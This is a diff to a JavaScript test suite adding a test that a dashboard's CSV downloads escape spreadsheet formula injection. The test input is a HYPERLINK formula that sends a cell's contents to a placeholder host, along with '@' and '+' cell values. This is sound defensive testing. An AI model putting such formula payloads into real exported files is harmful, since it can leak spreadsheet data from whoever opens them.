@@ -715,6 +715,13 @@ test('downloads: a CSV and a PNG reach the Host as { name, type, content }, and 
   assert.deepEqual(errors, []);
 });
 
+test('downloads: a CSV a script of the dashboard wrote itself gets the apostrophe where a spreadsheet would run a cell', async (t) => {
+  const { files, errors, ask } = downloading(t);
+  await ask(csvFile({ content: '\uFEFFname,amount\r\n=HYPERLINK("https://example.test/?"&A1),-12\r\n"@SUM(1)",+1\r\n' }));
+  assert.deepEqual(errors, []);
+  assert.equal(files[0].content, `\uFEFFname,amount\r\n"'=HYPERLINK(""https://example.test/?""&A1)",-12\r\n'@SUM(1),'+1\r\n`);
+});
+
 test('downloads: only text/csv and image/png', async (t) => {
   const { files, errors, ask } = downloading(t);
   for (const type of ['text/html', 'image/svg+xml', 'application/octet-stream', 'application/x-msdownload', 'text/csv; charset=utf-8', 'TEXT/CSV', '', undefined, null, 42, ['text/csv'], { toString: () => 'text/csv' }]) {
